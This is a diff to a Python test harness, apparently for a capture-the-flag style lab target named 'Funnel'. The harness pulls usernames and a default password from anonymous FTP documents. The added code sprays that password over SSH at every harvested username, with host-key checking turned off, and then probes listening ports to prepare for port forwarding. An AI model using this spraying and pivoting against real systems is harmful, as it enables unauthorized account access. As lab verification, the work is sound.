@@ -42,7 +42,7 @@ def ftp_retrieve(name):
 def read_fixture_documents():
     with ftplib.FTP() as ftp:
         ftp.connect(TARGET, 21, timeout=10)
-        assert ftp.getwelcome() == "220 Funnel FTP Server", "Unexpected FTP banner"
+        assert ftp.getwelcome().startswith("220 (vsFTPd 3.0.3)"), ftp.getwelcome()
         assert ftp.login().startswith("230"), "Anonymous FTP login failed"
         listing = []
         ftp.retrlines("LIST", listing.append)
@@ -91,12 +91,6 @@ def main():
     assert os.environ.get("TARGET", TARGET) == TARGET, "Only the isolated Funnel fixture is allowed"
     candidates, password = read_fixture_documents()
 
-    # Keep authentication assertions limited to this disposable fixture.
-    # The known positive identity is selected from the parsed document and
-    # the negative case uses a deliberately incorrect synthetic credential.
-    expected_identity = "christine"
-    assert expected_identity in candidates, "Guided checkpoint account is absent from the email"
-    selected = next(name for name in candidates if name == expected_identity)
     ssh_base = [
         "sshpass", "-e", "ssh", "-o", "StrictHostKeyChecking=no",
         "-o", "UserKnownHostsFile=/dev/null", "-o", "ConnectTimeout=5",
@@ -105,18 +99,34 @@ def main():
     ]
     ssh_env = dict(os.environ, SSHPASS=password)
     negative = run(
-        ssh_base + [f"{selected}@{TARGET}", "id -un"],
+        ssh_base + [f"{candidates[0]}@{TARGET}", "id -un"],
         env=dict(os.environ, SSHPASS="incorrect-fixture-test-value"),
         check=False, timeout=15,
     )
     assert negative.returncode != 0, "Incorrect fixture credential was accepted"
-    identity = run(
-        ssh_base + [f"{selected}@{TARGET}", "id -un"],
-        env=ssh_env, timeout=15,
-    ).stdout.strip()
-    assert identity == selected, "Authenticated fixture identity mismatch"
-    print("PASS: document-derived password authenticates the expected fixture account; negative control denied")
-    print("NOTE: independent discovery among candidate identities is not covered by this fixture assertion")
+
+    # Reproduce the player's password spray across every identity extracted
+    # from the welcome email instead of selecting Christine in the harness.
+    successful_identities = []
+    for candidate in candidates:
+        attempt = run(
+            ssh_base + [f"{candidate}@{TARGET}", "id -un"],
+            env=ssh_env, check=False, timeout=15,
+        )
+        if attempt.returncode == 0:
+            assert attempt.stdout.strip() == candidate, attempt.stdout
+            successful_identities.append(candidate)
+    assert successful_identities == ["christine"], successful_identities
+    selected = successful_identities[0]
+    print("PASS: password policy and welcome email identify the only SSH account accepting the default password")
+
+    # The unprivileged account cannot execute the local PostgreSQL client;
+    # the database is intentionally reached through SSH local forwarding.
+    local_psql = run(
+        ssh_base + [f"{selected}@{TARGET}", "psql --version"],
+        env=ssh_env, check=False, timeout=15,
+    )
+    assert local_psql.returncode != 0, "Christine unexpectedly has an executable local psql client"
 
     listener = run(
         ssh_base + [f"{selected}@{TARGET}", "ss -H -ltn"], env=ssh_env,
